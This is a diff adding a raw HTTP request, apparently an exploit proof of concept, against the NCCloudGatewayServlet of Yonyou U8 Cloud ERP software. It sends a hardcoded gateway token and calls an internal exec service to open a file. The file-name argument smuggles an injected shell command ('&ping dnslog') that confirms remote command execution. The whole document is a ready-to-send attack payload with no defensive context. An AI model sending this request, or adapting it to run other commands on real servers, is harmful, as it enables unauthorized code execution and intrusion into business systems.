@@ -1,0 +1,49 @@
+POST /service/NCCloudGatewayServlet HTTP/1.1
+Content-Type: application/json
+Host: 
+Gatewaytoken: TJ6RT-3FVCB-DPYP8-XF7QM-96FV3
+
+{
+    "accountCode": "U8cloud",
+    "groupCode": "123",
+    "user": "admin",
+    "serviceInfo": {
+        "serviceClassName": "com.ufida.zior.console.IActionInvokeService",
+        "serviceMethodName": "exec",
+        "serviceMethodArgInfo": [
+            {
+                "argType": {
+                    "body": "java.lang.String"
+                },
+                "argValue": {
+                    "body": "nc.bs.pub.util.ProcessFileUtils"
+                },
+                "agg": False,
+                "isArray": False,
+                "isPrimitive": true
+            },
+            {
+                "argType": {
+                    "body": "java.lang.String"
+                },
+                "argValue": {
+                    "body": "openFile"
+                },
+                "agg": False,
+                "isArray": False,
+                "isPrimitive": true
+            },
+            {
+                "argType": {
+                    "body": "java.lang.String"
+                },
+                "argValue": {
+                    "body": "webapps\\u8c_web\\app.html\"&ping dnslog"
+                },
+                "agg": False,
+                "isArray": False,
+                "isPrimitive": True
+            }
+        ]
+    }
+}
